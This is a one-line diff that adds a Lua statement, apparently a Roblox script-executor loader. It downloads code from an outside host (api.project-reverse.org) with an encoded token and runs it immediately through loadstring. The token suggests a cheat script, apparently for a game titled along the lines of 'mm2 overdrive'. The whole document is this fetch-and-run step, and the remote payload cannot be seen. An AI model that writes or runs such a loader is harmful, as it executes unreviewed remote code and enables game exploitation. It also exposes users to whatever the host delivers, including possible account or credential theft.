@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6ImEyNTZjNTFhLWE5ZDItNDRjMi1hYzBmLWRjNmIyMWQ4NzU5YiIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJtbTJvdmVyZHJpdmVvcmlnaW5hbCJ9fQ"))()
